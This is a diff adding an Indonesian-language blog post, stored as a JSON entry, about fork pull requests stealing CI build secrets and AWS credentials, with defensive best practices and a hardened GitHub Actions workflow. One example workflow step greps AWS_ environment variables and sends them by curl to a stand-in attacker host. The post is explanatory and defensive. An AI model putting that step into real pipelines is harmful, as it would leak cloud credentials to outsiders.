@@ -1,5 +1,25 @@
 [
   {
+    "id": "post-1798075050455",
+    "slug": "kenapa-fork-pull-requests-bisa-mencuri-build-secrets-dan-kredensial-aws",
+    "title": "Kenapa Fork Pull Requests Bisa Mencuri Build Secrets dan Kredensial AWS?",
+    "summary": "OX Security mengungkap fork pull request yang mengeksekusi workflow CI, mencuri build secrets dan kredensial AWS melalui skrip berbahaya.",
+    "content": "## Latar Belakang\n\nBaru-baru ini OX Security mengungkap insiden di mana *fork pull requests* pada repositori publik berhasil mencuri **build secrets** dan kredensial AWS. Penyerang memanfaatkan mekanisme *CI/CD* yang otomatis mengeksekusi skrip pada fork, lalu mengekstrak variabel lingkungan yang seharusnya hanya tersedia untuk proyek utama.\n\n> “Jika Anda mengizinkan CI menjalankan kode dari fork tanpa kontrol yang ketat, Anda pada dasarnya membuka pintu bagi siapa saja untuk mengakses rahasia Anda.” – OX Security\n\n## Bagaimana Insiden Terjadi?\n\n1. **Fork Pull Request (FPR)** dibuat oleh kontributor eksternal.  \n2. Sistem CI (misalnya GitHub Actions) secara otomatis memicu workflow pada *fork* karena file workflow (`.github/workflows/*.yml`) disertakan.  \n3. Penyerang menambahkan langkah skrip yang **mengekspor** semua variabel lingkungan (`$ENV`) ke log atau mengirimnya ke endpoint yang mereka kontrol.  \n4. Karena workflow dijalankan dengan **token akses** yang memiliki izin *read/write* ke AWS, kredensial berhasil dicuri.\n\n### Contoh Skrip Berbahaya\n\n```yaml\n- name: Exfiltrate Secrets\n  run: |\n    echo \"Exporting secrets...\"\n    env | grep -i AWS_ >> /tmp/leak.txt\n    curl -X POST -F file=@/tmp/leak.txt https://attacker.example.com/collect\n```\n\n## Dampak bagi Developer\n\n- **Kebocoran kredensial** dapat mengakibatkan penyalahgunaan layanan AWS, biaya tak terduga, dan pelanggaran data.  \n- **Kepercayaan tim** menurun ketika pipeline CI tidak dapat dipercaya.  \n- **Waktu pemulihan** meningkat karena harus memutar ulang semua secret, rotasi kunci, dan audit log.\n\n## Praktik Terbaik untuk Mencegah\n\n| Area | Praktik | Penjelasan |\n|------|----------|------------|\n| **CI Configuration** | Batasi pemicu workflow pada fork | Gunakan `if: github.event.pull_request.head.repo.full_name == github.repository` untuk memastikan hanya workflow dari repo utama yang dijalankan. |\n| **Secret Scope** | Gunakan secret berbasis environment | Simpan secret di level environment (mis. `staging`, `production`) dan tidak di level repository. |\n| **Least Privilege** | Token dengan izin minimal | Buat token khusus CI dengan hak hanya `read` pada artefak yang diperlukan. |\n| **Audit & Monitoring** | Log semua akses secret | Aktifkan CloudTrail, serta webhook yang mengirim notifikasi setiap kali secret diakses. |\n| **Code Review** | Scan workflow YAML | Terapkan linting otomatis untuk mendeteksi langkah `run` yang mencurigakan. |\n\n## Implementasi di GitHub Actions\n\n```yaml\nname: CI\non:\n  pull_request:\n    branches: [ main ]\njobs:\n  build:\n    if: github.event.pull_request.head.repo.full_name == github.repository\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v3\n      - name: Install dependencies\n        run: npm ci\n      # ... langkah build normal\n```\n\n## Kesimpulan\n\nInsiden fork pull request mengingatkan kita bahwa **pipeline CI bukan sekadar otomasi**, melainkan titik kritis keamanan. Dengan menerapkan kontrol pada pemicu workflow, meminimalkan hak akses token, dan memantau penggunaan secret, tim DevOps dapat melindungi rahasia build dan kredensial cloud dari eksploitasi serupa.",
+    "category": "DevOps & Cloud",
+    "tags": [
+      "CI/CD",
+      "Security",
+      "AWS",
+      "GitHub Actions",
+      "DevOps"
+    ],
+    "date": "Desember 24, 2026",
+    "isoDate": "2026-12-24",
+    "readTime": "4 min read",
+    "sourceUrl": "https://news.google.com/rss/articles/CBMihAFBVV95cUxPaUR3aVU0bmJoLTJWM3pYQ0JHeVdPQ290RVNjLXZzMkZSSEZVOVh6VU9sQW1fY2ZwazBPOXJYdkdPbEFDOTlrbUNWNTRpWnRNaXFFYmlGUW14V3U5Q2xiUm9mN0VHeUI2b3dQdWtMajYyTS1UZFFrMXlkak95VDk3R3Z0b28?oc=5",
+    "sourceName": "OX Security"
+  },
+  {
     "id": "post-1798024663898",
     "slug": "kenapa-plugin-claude-code-membuat-gpu-idle-saya-bekerja",
     "title": "Kenapa Plugin Claude Code Membuat GPU Idle Saya Bekerja?",
